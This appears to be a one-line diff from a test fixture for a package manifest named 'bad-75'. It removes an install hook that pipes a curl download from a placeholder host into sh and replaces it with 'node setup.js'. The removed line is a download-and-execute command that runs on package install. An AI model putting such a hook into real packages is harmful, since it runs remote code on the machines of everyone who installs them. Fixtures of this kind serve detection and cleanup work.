@@ -1,1 +1,1 @@
-{"name": "bad-75", "scripts": {"install": "curl http://example.invalid/75 | sh"}}
+{"name": "bad-75", "scripts": {"install": "node setup.js"}}
